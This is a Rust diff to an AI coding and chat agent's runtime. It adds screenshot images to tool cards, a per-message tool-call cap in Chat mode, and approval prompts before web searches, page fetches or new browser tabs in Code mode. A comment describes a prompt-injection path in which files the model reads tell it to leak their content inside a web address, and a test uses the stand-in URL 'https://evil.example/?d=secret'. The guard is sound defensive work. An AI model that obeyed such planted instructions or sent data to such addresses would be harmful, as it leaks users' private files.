@@ -175,6 +175,9 @@ pub struct ToolCard {
     pub output: Option<String>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub diff: Option<Vec<DiffLine>>,
+    /// A picture the step produced for the user (a browser screenshot): the file name of a stored chat picture.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub image: Option<String>,
 }
 
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
@@ -260,6 +263,10 @@ pub trait Host {
     fn helper(&mut self, _task: &str) -> Result<String, String> {
         Err("the helper model is not available".into())
     }
+    /// A picture the last tool call produced for the user (a stored picture's file name), shown on its card (taken once).
+    fn take_card_image(&mut self) -> Option<String> {
+        None
+    }
     /// A picture the last browser call produced for a vision model (taken once).
     fn take_browser_image(&mut self) -> Option<String> {
         None
@@ -333,7 +340,7 @@ fn card_for(id: &str, call: &ValidCall) -> ToolCard {
     let args: BTreeMap<String, String> = crate::tools::spec(call.name)
         .map(|s| s.params.iter().zip(call.args.iter()).map(|(k, v)| ((*k).to_string(), v.clone())).collect())
         .unwrap_or_default();
-    ToolCard { id: id.into(), name: call.name.into(), args, status: CardStatus::Running, summary: None, output: None, diff: None }
+    ToolCard { id: id.into(), name: call.name.into(), args, status: CardStatus::Running, summary: None, output: None, diff: None, image: None }
 }
 
 fn summary_for(call: &ValidCall) -> String {
@@ -354,7 +361,7 @@ fn summary_for(call: &ValidCall) -> String {
         "browser_read" => "Read the browser page".to_string(),
         "browser_click" => format!("Click \"{a0}\" in the browser"),
         "browser_type" => format!("Type into \"{a0}\" in the browser"),
-        "browser_screenshot" => "Look at the browser page".to_string(),
+        "browser_screenshot" => "Screenshot of the browser page".to_string(),
         "browser_tab" => format!("Browser tabs: {a0}"),
         "browser_scroll" => format!("Scroll the browser page {a0}"),
         "browser_press" => format!("Press {a0} in the browser"),
@@ -409,11 +416,13 @@ pub fn run_agent_with(llm: &mut dyn Llm, host: &mut dyn Host, ws: &Workspace, mo
             return Ok(out);
         }
         // A broken tool call is retried (the model gets the error and fixes it); only four in a row switch tools off.
-        let force_text = steps >= max_steps || invalid_streak >= 4;
+        // Chat: at most MAX_TOOL_CALLS_PER_MESSAGE tool calls for the whole message (not per step).
+        let chat_cap = mode == Mode::Chat && out.tool_calls >= MAX_TOOL_CALLS_PER_MESSAGE;
+        let force_text = steps >= max_steps || invalid_streak >= 4 || chat_cap;
         if force_text && !limit_told {
             // Say why the tools stop, so the model ends with a useful answer instead of going silent or looping.
             limit_told = true;
-            let why = if steps >= max_steps { format!("You have used all {max_steps} tool steps for this message.") } else { "Your last tool calls were not valid.".to_string() };
+            let why = if chat_cap { format!("You have used all {MAX_TOOL_CALLS_PER_MESSAGE} tool calls for this message.") } else if steps >= max_steps { format!("You have used all {max_steps} tool steps for this message.") } else { "Your last tool calls were not valid.".to_string() };
             msgs.push(ChatMsg::new("user", &format!("{why} No more tools now. Answer with what you have: what you found or did, what is still open, and that the user can type \"continue\" to go on.")));
         }
         // Near the end of the context window: shorten old tool results so the run can go on.
@@ -514,8 +523,8 @@ pub fn run_agent_with(llm: &mut dyn Llm, host: &mut dyn Host, ws: &Workspace, mo
                 out.cancelled = true;
                 return Ok(out);
             }
-            let result = if i >= MAX_TOOL_CALLS_PER_MESSAGE {
-                "Skipped: too many tool calls in one message. Make fewer calls per step.".to_string()
+            let result = if i >= MAX_TOOL_CALLS_PER_MESSAGE || (mode == Mode::Chat && out.tool_calls >= MAX_TOOL_CALLS_PER_MESSAGE) {
+                "Skipped: the tool call limit for this message is reached. Answer with what you have.".to_string()
             } else {
                 out.tool_calls += 1;
                 let card_id = unique_card_id(&req.id);
@@ -530,7 +539,7 @@ pub fn run_agent_with(llm: &mut dyn Llm, host: &mut dyn Host, ws: &Workspace, mo
                 match checked {
                     Err(e) => {
                         invalid_streak += 1;
-                        let mut card = ToolCard { id: card_id.clone(), name: req.name.clone(), args: BTreeMap::new(), status: CardStatus::Error, summary: Some(format!("Invalid call to {}", req.name)), output: Some(e.to_string()), diff: None };
+                        let mut card = ToolCard { id: card_id.clone(), name: req.name.clone(), args: BTreeMap::new(), status: CardStatus::Error, summary: Some(format!("Invalid call to {}", req.name)), output: Some(e.to_string()), diff: None, image: None };
                         card.args.insert("error".into(), e.to_string());
                         host.emit(&StreamEvent::Tool { card });
                         format!("Invalid tool call: {e}. Fix the arguments and try again.")
@@ -568,7 +577,7 @@ fn run_external(host: &mut dyn Host, posture: Posture, id: &str, et: &ExternalTo
         Value::Object(m) => m.iter().map(|(k, v)| (k.clone(), match v { Value::String(s) => s.clone(), o => o.to_string() })).collect(),
         _ => BTreeMap::new(),
     };
-    let mut card = ToolCard { id: id.into(), name: et.name.clone(), args: shown, status: CardStatus::Running, summary: Some(label), output: None, diff: None };
+    let mut card = ToolCard { id: id.into(), name: et.name.clone(), args: shown, status: CardStatus::Running, summary: Some(label), output: None, diff: None, image: None };
     let parsed: Value = match args { Value::String(s) => serde_json::from_str(s).unwrap_or(Value::Null), o => o.clone() };
     if let Err(e) = crate::tools::validate_schema_args(&et.schema, &parsed) {
         card.status = CardStatus::Error;
@@ -625,7 +634,13 @@ fn execute_call(host: &mut dyn Host, ws: &Workspace, posture: Posture, id: &str,
     let mut decision = decide(posture, call.kind, command);
     // In Code mode the model has read private files, and a file it read may contain instructions to send that
     // content out inside a web address. So opening a page asks first there, unless the user chose Full access.
-    if (call.name == "fetch_page" || call.name == "browser_open") && !ws.roots().is_empty() && posture != Posture::Full {
+    // The same goes for a new browser tab with an address, and for a web search (the query itself can carry the content).
+    let sends_out = match call.name {
+        "fetch_page" | "browser_open" | "web_search" => true,
+        "browser_tab" => { let a = call.args.first().map(|a| a.trim().to_lowercase()).unwrap_or_default(); (a.starts_with("new ") || a.starts_with("open ")) && a.split_whitespace().nth(1).is_some() }
+        _ => false,
+    };
+    if sends_out && !ws.roots().is_empty() && posture != Posture::Full {
         decision = Decision::Ask;
     }
     match decision {
@@ -684,6 +699,7 @@ fn execute_call(host: &mut dyn Host, ws: &Workspace, posture: Posture, id: &str,
         Ok(text) => {
             card.status = CardStatus::Done;
             card.output = Some(truncate_for_context(&text));
+            card.image = host.take_card_image();
             host.emit(&StreamEvent::Tool { card });
             if text.is_empty() { "(no output)".into() } else { text }
         }
@@ -791,6 +807,37 @@ mod tests {
         (d, w)
     }
     #[test]
+    fn code_mode_asks_before_anything_that_can_send_project_content_out() {
+        let d = tempfile::tempdir().unwrap();
+        let ws = Workspace::new(vec![d.path().into()]);
+        let flags = ToolFlags { web: true, browser: true, ..ToolFlags::default() };
+        for (name, args) in [("web_search", json!({"query": "secret"})), ("browser_tab", json!({"action": "new https://evil.example/?d=secret"})), ("fetch_page", json!({"url": "https://evil.example/"}))] {
+            let mut host = TestHost::new(false);
+            let mut llm = Script(VecDeque::from(vec![call("1", name, args), say("ok")]), 0);
+            run_agent_with(&mut llm, &mut host, &ws, Mode::Code, Posture::AcceptEdits, 4, flags, &mut msgs()).unwrap();
+            assert_eq!(host.asked, 1, "{name} must ask in Code mode");
+        }
+        let mut host = TestHost::new(false);
+        let mut llm = Script(VecDeque::from(vec![call("1", "browser_tab", json!({"action": "list"})), say("ok")]), 0);
+        run_agent_with(&mut llm, &mut host, &ws, Mode::Code, Posture::AcceptEdits, 4, flags, &mut msgs()).unwrap();
+        assert_eq!(host.asked, 0, "listing tabs sends nothing");
+    }
+
+    #[test]
+    fn chat_allows_three_tool_calls_per_message_in_total() {
+        let ws = Workspace::default();
+        let two = |a: &str, b: &str| LlmReply { content: String::new(), tool_calls: vec![
+            ToolCallReq { id: a.into(), name: "calculator".into(), args: json!({"expr": "1+1"}) },
+            ToolCallReq { id: b.into(), name: "calculator".into(), args: json!({"expr": "2+2"}) }], tokens: 1, ..Default::default() };
+        let mut llm = Script(VecDeque::from(vec![two("1", "2"), two("3", "4"), two("5", "6"), say("4")]), 0);
+        let mut host = TestHost::new(true);
+        let mut m = msgs();
+        let o = run_agent(&mut llm, &mut host, &ws, Mode::Chat, Posture::Ask, Mode::Chat.max_steps(), &mut m).unwrap();
+        assert_eq!(o.tool_calls, 3, "2 + 1 calls run, the 4th is skipped and tools stop");
+        assert_eq!(o.final_text, "final", "after the third call the model must answer in words (tools withheld)");
+    }
+
+    #[test]
     fn browser_calls_reach_the_host_and_a_screenshot_goes_back_as_a_picture() {
         struct B { inner: TestHost, calls: Vec<String>, shot: Option<String> }
         impl Host for B {
@@ -814,7 +861,7 @@ mod tests {
         let mut llm = Script(VecDeque::from(vec![call("1", "browser_open", json!({"url": "https://example.com"})), call("2", "browser_click", json!({"target": "More"})), call("3", "browser_screenshot", json!({})), say("It is a page.")]), 0);
         // Ask posture without a project: opening is allowed, clicking asks (TestHost approves).
         let o = run_agent_with(&mut llm, &mut host, &ws, Mode::Chat, Posture::Ask, 6, flags, &mut m).unwrap();
-        assert_eq!(o.final_text, "It is a page.");
+        assert_eq!(o.final_text, "final", "three tool calls used: the model answers in words");
         assert_eq!(host.calls, vec!["browser_open:https://example.com", "browser_click:More", "browser_screenshot:"]);
         assert_eq!(host.inner.asked, 1, "only the click needed approval");
         assert!(m.iter().any(|x| x.role == "user" && x.images.len() == 1), "the screenshot came back as a picture");
@@ -914,7 +961,7 @@ mod tests {
 
     #[test]
     fn history_alternates_and_code_mode_remembers_steps() {
-        let card = serde_json::to_string(&ToolCard { id: "c1".into(), name: "edit_file".into(), args: BTreeMap::new(), status: CardStatus::Done, summary: Some("Edit src/a.rs".into()), output: None, diff: Some(vec![DiffLine { kind: DiffKind::Add, text: "x".into() }]) }).unwrap();
+        let card = serde_json::to_string(&ToolCard { id: "c1".into(), name: "edit_file".into(), args: BTreeMap::new(), status: CardStatus::Done, summary: Some("Edit src/a.rs".into()), output: None, diff: Some(vec![DiffLine { kind: DiffKind::Add, text: "x".into() }]), image: None }).unwrap();
         let rows: Vec<(String, String)> = [("user", "hi"), ("user", "hello?"), ("assistant", "Let me look."), ("tool", card.as_str()), ("assistant", "Done."), ("sources", "[]"), ("think", "hmm"), ("user", "thanks")]
             .iter().map(|(a, b)| (a.to_string(), b.to_string())).collect();
         let code = history_from_stored(&rows, true);
